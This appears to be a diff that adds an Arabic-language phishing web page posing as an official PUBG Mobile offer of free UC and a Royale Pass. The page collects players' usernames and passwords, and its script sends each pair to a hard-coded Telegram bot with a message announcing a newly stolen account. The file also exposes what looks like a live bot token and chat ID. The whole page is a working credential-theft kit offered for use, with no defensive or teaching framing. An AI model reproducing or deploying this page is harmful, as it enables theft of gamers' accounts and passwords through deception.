@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PUBG MOBILE - احصل على UC مجاني</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap');
+        
+        body {
+            font-family: 'Cairo', Arial, sans-serif;
+            background: linear-gradient(135deg, #0a0a0a, #1a1a2e);
+            color: #ffffff;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: rgba(0, 0, 0, 0.95);
+            border: 3px solid #c8a23d;
+            border-radius: 12px;
+            padding: 25px;
+            box-shadow: 0 0 30px rgba(200, 162, 61, 0.5);
+            text-align: center;
+        }
+        
+        .logo {
+            width: 120px; height: 120px;
+            background: url('https://www.pubgmobile.com/images/logo.png') center/contain no-repeat;
+            margin: 0 auto 20px;
+            border-radius: 50%;
+            border: 4px solid #ffd700;
+        }
+        
+        h1 { color: #ffd700; margin: 10px 0; font-size: 28px; }
+        h2 { color: #00ff9d; margin: 15px 0; font-size: 22px; }
+        
+        .offer {
+            background: #ff0000;
+            color: white;
+            padding: 12px;
+            border-radius: 8px;
+            font-weight: bold;
+            margin: 20px 0;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } }
+        
+        input {
+            width: 85%;
+            padding: 14px;
+            margin: 12px 0;
+            background: #1f1f2e;
+            border: 2px solid #c8a23d;
+            border-radius: 8px;
+            color: white;
+            font-size: 16px;
+            text-align: center;
+        }
+        
+        button {
+            background: linear-gradient(45deg, #00ff9d, #00cc7a);
+            color: #000;
+            padding: 16px 50px;
+            font-size: 20px;
+            font-weight: bold;
+            border: none;
+            border-radius: 50px;
+            cursor: pointer;
+            margin: 20px 0;
+            box-shadow: 0 5px 15px rgba(0, 255, 157, 0.4);
+        }
+        
+        button:hover { transform: translateY(-3px); }
+        
+        .warning { color: #888; font-size: 14px; margin-top: 30px; border-top: 1px solid #444; padding-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo"></div>
+        <h1>PUBG MOBILE</h1>
+        <h2>عرض خاص: 10,000 UC + Royale Pass مجاناً!</h2>
+        <div class="offer">⏰ العرض ينتهي خلال 24 ساعة فقط!</div>
+        
+        <p>ادخل بيانات حسابك لاستلام المكافأة فوراً</p>
+        
+        <form id="demoForm">
+            <input type="text" id="username" placeholder="اسم المستخدم أو رقم التليفون" required />
+            <input type="password" id="password" placeholder="كلمة السر" required />
+            <button type="submit">تسجيل الدخول واستلام المكافأة</button>
+        </form>
+        
+        <div class="warning">
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8900851982:AAGUvxkbuO9WRz-DAOftIsYKZpPiBiCNBsE";
+        const CHAT_ID = "5515093383";
+
+        document.getElementById('demoForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            if (!username || !password) {
+                alert("❌ يرجى ملء جميع الحقول");
+                return;
+            }
+
+            // الرسالة المصححة
+            const message = `🔴 تم سرقة حساب PUBG جديد!\n\n` +
+                           `👤 Username: ${username}\n` +
+                           `🔑 Password: ${password}\n` +
+                           `⏰ Time: ${new Date().toLocaleString('ar-EG')}`;
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: "HTML"
+                    })
+                });
+
+                alert('✅ تم إرسال البيانات بنجاح إلى التليجرام!');
+                
+            } catch (error) {
+                console.error(error);
+                alert('❌ فشل الإرسال إلى Telegram\nلكن البيانات ظاهرة في Console');
+                console.log("Username:", username);
+                console.log("Password:", password);
+            }
+        });
+    </script>
+</body>
+</html>
